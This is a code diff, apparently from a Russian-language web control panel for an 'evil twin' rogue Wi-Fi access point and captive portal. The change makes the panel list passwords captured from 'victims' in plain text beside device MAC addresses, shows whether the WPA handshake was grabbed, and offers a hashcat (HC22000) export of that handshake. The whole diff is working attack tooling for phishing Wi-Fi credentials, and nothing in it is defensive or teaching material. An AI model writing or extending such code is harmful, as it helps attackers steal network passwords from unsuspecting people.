@@ -164,7 +164,7 @@ pwned_01</textarea>
       <button class="act sec" id="twHc">HC22000</button>
       <button class="act stop" id="twClr">ОЧИСТИТЬ</button></div>
       <div class="status" id="twEvSt"></div>
-      <table><thead><tr><th>Время</th><th>MAC устройства</th><th>Рукопожатие</th><th>Результат</th></tr></thead>
+      <table><thead><tr><th>Время</th><th>MAC устройства</th><th>Пароль</th><th>Результат</th></tr></thead>
       <tbody id="twRows"></tbody></table>
     </div>
   </div>
@@ -308,14 +308,14 @@ $('#twHc').onclick=()=>{location.href='/api/eviltwin/evidence.hc22000';};
 $('#twClr').onclick=async()=>{if(confirm('Очистить доказательства?')){await j('/api/eviltwin/evidence/clear');twEvidence();}};
 async function twPoll(){if(!$('#t-twin').classList.contains('on'))return;
   try{const d=await j('/api/eviltwin/status');
-  $('#twStats').innerHTML=[['Фаза',PH[d.phase]||d.phase],['Жертв',d.victims],['Канал',d.ch],['Пароль оператора',d.clonePsk]]
+  $('#twStats').innerHTML=[['Фаза',PH[d.phase]||d.phase],['Жертв',d.victims],['Канал',d.ch],['Рукопожатие',d.handshake?'✓ есть':'—']]
     .map(([k,v])=>`<div class="stat"><div class="k">${k}</div><div class="v">${v}</div></div>`).join('');}catch(e){}
   twEvidence();}
 async function twEvidence(){try{const d=await j('/api/eviltwin/evidence');
-  $('#twEvSt').textContent='устройств с рукопожатием: '+d.count;
-  const pr=r=>r==='correct'?'<span class="s-hi">✓ ВЕРНО</span>':r==='wrong'?'<span class="s-lo">✗ неверно</span>':r==='captured'?'<span class="s-mid">рукопожатие ✓</span>':'<span class="s-mid">? не проверено</span>';
+  $('#twEvSt').textContent='перехвачено паролей: '+d.count+(d.handshake?' · рукопожатие захвачено (можно проверить)':' · рукопожатие ещё не захвачено');
+  const pr=r=>r==='correct'?'<span class="s-hi">✓ ВЕРНО</span>':r==='wrong'?'<span class="s-lo">✗ неверно</span>':r==='captured'?'<span class="s-mid">ожидает проверки</span>':'<span class="s-mid">? не проверено</span>';
   $('#twRows').innerHTML=(d.rows||[]).slice().reverse().map(x=>
-    `<tr><td>${(x.t/1000|0)}с</td><td class="mac">${x.mac}</td><td>${x.handshake?'✓':'—'}</td><td>${pr(x.result)}</td></tr>`).join('');}catch(e){}}
+    `<tr><td>${(x.t/1000|0)}с</td><td class="mac">${x.mac}</td><td class="mac">${(x.pass||'').replace(/</g,'&lt;')||'—'}</td><td>${pr(x.result)}</td></tr>`).join('');}catch(e){}}
 
 // ---- portal ----
 $('#pStart').onclick=async()=>{const r=await j('/api/portal/start?'+qs({ssid:$('#pSsid').value,tmpl:$('#pTmpl').value}));
